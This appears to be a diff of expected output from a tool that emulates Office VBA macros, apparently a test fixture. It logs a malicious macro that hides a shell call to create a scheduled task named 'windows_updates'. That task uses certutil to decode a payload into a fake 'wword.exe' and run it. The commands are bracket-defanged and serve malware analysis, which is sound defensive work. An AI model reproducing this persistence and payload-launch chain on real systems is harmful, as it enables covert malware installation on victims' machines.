@@ -19,4 +19,4 @@ VBA-PCode:Module1:33::Textbox_reader             , PartialEvaluation , textFile.
 VBA-PCode:Module1:34::Textbox_reader             , PartialEvaluation , textFile.Close
 VBA-PCode:Module1:4::BracnchExecution            , CallEvaluation    , ScheduleTask()
 VBA-PCode:Module1:39::ScheduleTask               , StringValue       , strCommand -> "sc[h]tasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR \"cm[d] /c ce[r]tutil -decode C:\\~Microsoft365\\support.txt C:\\~Microsoft365\\wword[.]exe && C:\\~Microsoft365\\wword[.]exe\""
-VBA-PCode:Module1:39::ScheduleTask               , HostAction        , Shell("cm[d] /c sc[h]tasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR \"\"cm[d] /c ce[r]tutil -decode C:\\~Microsoft365\\support.txt C:\\~Microsoft365\\wword[.]exe && C:\\~Microsoft365\\wword[.]exe\"\"", vbHide)
+VBA-PCode:Module1:39::ScheduleTask               , HostAction        , Shell("cm[d] /c sc[h]tasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR \"cm[d] /c ce[r]tutil -decode C:\\~Microsoft365\\support.txt C:\\~Microsoft365\\wword[.]exe && C:\\~Microsoft365\\wword[.]exe\"", vbHide)
